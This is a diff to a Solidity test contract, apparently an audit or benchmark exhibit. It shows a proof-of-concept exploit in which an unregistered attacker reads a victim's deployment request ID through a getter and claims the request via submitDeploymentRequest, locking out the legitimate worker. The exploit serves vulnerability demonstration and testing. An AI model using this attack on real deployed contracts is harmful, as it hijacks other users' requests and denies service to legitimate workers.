@@ -1,54 +1,66 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 
 contract Exploit_149_L09_r1 is ExhibitHarness {
-    address constant USER = address(0x1234);
-    address constant WORKER = address(0xC0FFEE);
-    address constant ATTACKER = address(0xBEEF);
-
-    function _createRequest(bytes32 pid, string memory proposal)
-        private
-        returns (bytes32 requestID)
-    {
-        vm.prank(USER);
-        requestID = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "https://example.com");
-    }
-
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        _attacker(ATTACKER);
+        address victim = vm.addr(0xB0B);
+        address attacker = vm.addr(0xBAD);
 
-        // Legitimate worker registers a public key (normal setup).
-        vm.prank(WORKER);
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+
+        // Legitimate worker registration (normal setup).
+        vm.prank(workerAddress);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        bytes32 p1 = keccak256("project-one");
-        bytes32 p2 = keccak256("project-two");
-        bytes32 r1 = _createRequest(p1, "proposal-one");
-        bytes32 r2 = _createRequest(p2, "proposal-two");
+        // Request A: legitimate worker successfully claims it before the attack.
+        bytes32 pidA = bytes32(uint256(0xA1));
+        bytes32 reqA = _createRequest(victim, pidA, "proposalA");
 
-        // Before attack: legitimate worker can claim a fresh request.
-        vm.prank(WORKER);
+        vm.prank(workerAddress);
         bool okBefore = _probe(
-            "legitimateWorkerSubmit",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (p1, r1))
+            _claimData(pidA, reqA)
         );
-        assertTrue(okBefore, "legitimate worker could not claim before attack");
+        assertTrue(okBefore, "legitimate claim before attack failed");
 
-        // Attacker is a fresh EOA with no setWorkerPublicKey registration and no stake.
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(p2, r2);
+        // Request B: victim creates a fresh request; attacker discovers its ID via getter.
+        bytes32 pidB = bytes32(uint256(0xB2));
+        bytes32 reqB = _createRequest(victim, pidB, "proposalB");
 
-        // After attack: legitimate worker cannot claim the fresh request r2.
-        vm.prank(WORKER);
+        vm.prank(attacker);
+        bytes32 discovered = blueprint.getLatestDeploymentRequestID(victim);
+        assertEq(discovered, reqB, "getter did not expose victim requestID");
+
+        // Unregistered attacker claims the request.
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(pidB, discovered);
+
+        // Legitimate worker can no longer claim the fresh request.
+        vm.prank(workerAddress);
         bool okAfter = _probe(
-            "legitimateWorkerSubmit",
+            "submitDeploymentRequest",
             address(blueprint),
-            abi.encodeCall(blueprint.submitDeploymentRequest, (p2, r2))
+            _claimData(pidB, discovered)
         );
-        assertFalse(okAfter, "legitimate worker still able to claim after attacker takeover");
+        assertFalse(okAfter, "legitimate claim after attack unexpectedly succeeded");
+    }
+
+    function _createRequest(address user, bytes32 pid, string memory proposal)
+        private
+        returns (bytes32 req)
+    {
+        vm.prank(user);
+        req = blueprint.createProjectIDAndDeploymentRequest(pid, proposal, "serverURL");
+    }
+
+    function _claimData(bytes32 pid, bytes32 req) private pure returns (bytes memory) {
+        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
     }
 }
